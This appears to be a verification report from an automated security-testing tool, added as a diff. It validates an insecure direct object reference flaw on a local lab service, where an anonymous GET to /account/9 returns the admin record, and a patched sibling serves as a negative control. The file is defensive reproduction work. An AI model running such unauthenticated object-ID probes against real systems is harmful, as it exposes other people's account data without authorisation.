@@ -1,0 +1,20 @@
+# SCOPEHOUND claim c-8 — idor
+severity: Medium   status: Validated
+surface : http://127.0.0.1:8081/account/
+text    : /account/{id} has no ownership check; anonymous read of admin record.
+verifier: repro + negative + positive all survived (patched target did not reproduce the marker)
+
+## Independent re-run by the Verifier
+  request: GET http://127.0.0.1:8081/account/9
+  response status : 200
+  marker '"username":"admin"' in body: YES (validated)
+  evidence (first 500 chars of body):
+    {"id":9,"username":"admin","email":"admin@example.com","admin":true}
+  body_sha256: dce8e2ec7d2deec024a584664604b02f9ce751bc48bea2407a20940522c78b7b
+
+## Negative control — same path on the patched sibling (:8083)
+  request: GET http://127.0.0.1:8083/account/9
+  marker present in patched response: NO -> PASS  (expected: NO)
+  evidence (first 300 chars of patched body):
+    {"error":"authentication required"}
+  positive control: probe of /healthz on the patched sibling returned HTTP 200 with no marker => PASS
